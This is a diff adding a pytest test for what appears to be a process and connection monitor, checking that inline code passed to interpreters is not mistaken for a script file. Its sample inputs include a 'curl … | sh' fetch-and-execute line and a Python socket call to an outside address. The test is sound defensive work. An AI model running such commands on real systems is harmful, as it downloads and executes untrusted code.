@@ -299,3 +299,24 @@ def test_learning_sums_unmatched_connections_over_its_scans_in_one_gap(tmp_path,
     result = ew.learn(tmp_path / "once.json", closings=None)
     assert result["gaps"] == ["2 outgoing connections could not be matched to a program; run as root to see every "
                               "process"], "one scan reads as it always did"
+
+
+@pytest.mark.parametrize("path,argv,given", [
+    ("/usr/bin/python3.12", ["python3", "-c", "import socket; socket.create_connection(('203.0.113.9', 443))"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-Ic", "import socket"], "-Ic"),
+    ("/usr/bin/bash", ["bash", "-lc", "curl -s https://example.invalid | sh"], "-lc"),
+    ("/usr/bin/perl", ["perl", "-e", "use IO::Socket"], "-e"),
+    ("/usr/bin/node", ["node", "--eval", "require('net')"], "--eval"),
+    ("/usr/bin/pwsh", ["pwsh", "-Command", "Invoke-WebRequest x"], "-Command")])
+def test_a_program_given_as_text_is_not_a_script_in_the_working_folder(path, argv, given):
+    """`python3 -c CODE` run in /tmp was read as the script `/tmp/CODE`: a program from a temporary folder, named
+    after its code and the folder it ran in."""
+    for cwd in ("/tmp", "/home/u"):
+        info = dict(path=path, argv=argv, cwd=cwd)
+        assert ew.script(info) == given
+        assert not ew._temporary(dict(executable=path, deleted=False, script=ew.script(info)))
+    # A file is still a file: an option before it, or the same letter after it, changes nothing.
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-u", "x.py", "-c"], cwd="/tmp")) == "/tmp/x.py"
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-E", "/tmp/x.py"], cwd="/")) == "/tmp/x.py"
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-m", "http.server"], cwd="/")) == \
+        "-m http.server"
